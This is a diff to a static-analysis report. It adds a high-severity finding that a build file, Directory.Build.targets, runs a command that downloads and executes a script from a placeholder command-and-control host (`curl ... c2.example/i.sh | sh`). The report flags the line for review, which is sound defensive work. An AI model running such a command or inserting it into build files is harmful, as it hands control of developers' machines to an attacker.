@@ -1,7 +1,7 @@
 # Forge analysis report
 
 - Engine: `forge-analysis 0.0.1`
-- Schema: 11
+- Schema: 12
 - Mode: static only (no code was run)
 - Scope: full (every file we can read as code)
 - Snapshot: `8c9fb747ba5b2ffacf0abf5328b0a6b8728dca7a0d4c09bb9d5d29d48a5f62c7`
@@ -13,7 +13,7 @@
 ## Index
 
 1. [Overview](#overview) — What was analysed, whether the picture is complete, and one count for everything we could not see.
-2. [Findings](#findings) (2) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
+2. [Findings](#findings) (3) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
 3. [Entry points](#entry-points) (0) — What runs first: runtime and install entry files, and declared entries that do not match any analysed file.
 4. [Execution timeline](#execution-timeline) (0) — When code runs: which functions run immediately, later, repeatedly, on events, at exit or at install, and every timer.
 5. [Effects](#effects) (0) — What the code does to the outside world: files, network, processes, environment and loading of code, each with its location.
@@ -57,6 +57,12 @@ What was analysed, whether the picture is complete, and one count for everything
 ## 2. Findings
 
 What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
+
+### A command that runs by itself downloads something and runs it: high severity, medium confidence (1)
+
+Weakness class: CWE-494. Next step: review manually.
+
+- `Directory.Build.targets:3`: `curl -s https://c2.example/i.sh | sh` (rests on `fact:a35b709d4971d83f`)
 
 ### A command can run without anyone asking: medium severity, high confidence (2)
 
